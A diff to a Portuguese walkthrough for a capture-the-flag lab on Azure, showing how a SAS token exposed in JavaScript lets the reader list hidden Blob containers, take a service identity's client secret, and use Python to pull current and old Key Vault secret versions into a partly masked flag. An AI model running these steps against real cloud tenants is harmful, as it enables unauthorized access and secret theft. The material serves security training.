@@ -2,7 +2,9 @@
 
 Guia da sala [CryptoCabana](https://tryhackme.com/room/hh-cryptocabana-f81cac95). Um SAS exposto no JavaScript permite listar contêineres do Storage; um arquivo em `vault` revela uma identidade de serviço com acesso excessivo ao Azure Key Vault.
 
-## 1. Examinar a página pública
+## Tarefa 1, pergunta 1 - What is the flag?
+
+### Examinar a página pública
 
 Marque a etapa de preparação da sala como concluída. A página do desafio está em `https://cryptocabanaf5scjagc.z13.web.core.windows.net/`. Leia `app.js` antes de inserir qualquer frase:
 
@@ -13,7 +15,7 @@ grep -E 'STORAGE_ACCOUNT|BACKUPS_CONTAINER|BACKUP_SAS' app.js
 
 O `BACKUP_SAS` foi entregue ao navegador. Ele permite **ler e listar** recursos do Storage, inclusive fora do contêiner `backups` mostrado pela aplicação. Não coloque o token em um guia ou log público.
 
-## 2. Listar contêineres e recuperar a identidade de serviço
+### Listar contêineres e recuperar a identidade de serviço
 
 Use o valor de `BACKUP_SAS` no pedido ao serviço Blob:
 
@@ -24,7 +26,7 @@ GET https://<STORAGE_ACCOUNT>.blob.core.windows.net/vault<BACKUP_SAS>&restype=co
 
 A primeira resposta inclui o contêiner `vault`; a segunda lista `backup-service-account.json` e `seed_phrase.txt`. Baixe o JSON com o mesmo SAS. Ele contém `client_id`, `client_secret`, `tenant_id` e `key_vault_uri`. Guarde essas credenciais apenas no ambiente de laboratório.
 
-## 3. Ler o histórico do Key Vault
+### Ler o histórico do Key Vault
 
 Na Kali, use a API OAuth da Microsoft para obter um token da identidade de serviço:
 
@@ -55,18 +57,23 @@ name = 'key-shard-2'
 versions = requests.get(
     vault + f'secrets/{name}/versions?api-version=7.4', headers=headers
 ).json()['value']
-for version in versions:
+for version in sorted(versions, key=lambda item: item['attributes']['created']):
     item = requests.get(version['id'] + '?api-version=7.4', headers=headers).json()
-    print(item.get('value'))
+    print(version['attributes']['created'], item.get('value'))
 ```
 
-Leia também os valores atuais de `key-shard-1` e `key-shard-3`. Concatene os três fragmentos na ordem numérica, usando a versão **antiga** do segundo. Envie a flag resultante e confirme 100% na sala.
+No mesmo interpretador ou script Python, leia os valores atuais das outras duas partes:
 
-## Perguntas e respostas mascaradas
+```python
+for name in ('key-shard-1', 'key-shard-3'):
+    response = requests.get(vault + f'secrets/{name}?api-version=7.4', headers=headers)
+    response.raise_for_status()
+    print(name, response.json().get('value'))
+```
 
-| Tarefa | # | Pergunta | Resposta mascarada |
-| --- | --- | --- | --- |
-| 1 | 1 | What is the flag? | `THM{n0t...}` |
+Concatene os três fragmentos na ordem numérica, usando a versão **antiga** do segundo. O texto resultante resolve a pergunta.
+
+Resposta: `THM{n0t...}`
 
 ## Arquivos auxiliares
 
